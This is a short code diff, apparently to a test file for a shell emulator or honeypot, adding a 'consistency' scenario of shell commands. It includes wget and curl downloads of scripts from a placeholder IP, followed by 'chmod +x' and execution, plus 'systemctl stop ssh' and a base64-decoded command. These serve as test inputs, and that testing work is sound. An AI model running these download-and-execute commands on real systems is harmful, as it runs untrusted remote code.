@@ -77,6 +77,13 @@ SCENARIOS = {
         "Q='two words'", "echo $Q", "export X=7", "echo $X", "printenv X",
         "V=$(uname -r)", "echo $V", "P=$(echo bHMgLWxh | base64 -d)", "echo $P",
     ],
+    "consistency": [
+        ">/tmp/e", "ls -l /tmp/e", "echo hi > /tmp/e", ">>/tmp/e", "cat /tmp/e",
+        ">/tmp/e", "cat /tmp/e", ">/etc", ">/nonexistent/f",
+        "H=203.0.113.50", "wget http://$H/z.sh", "V=$(uname -r)", "echo $V", "echo '$H'",
+        "systemctl stop ssh", "systemctl status ssh | head -3", "systemctl is-active ssh | wc -c",
+        "watch --version", "htop --version",
+    ],
     "downloads": [
         "wget http://203.0.113.50/x.sh", "curl -O http://203.0.113.50/y.sh",
         "ls -l", "chmod +x x.sh", "./x.sh",
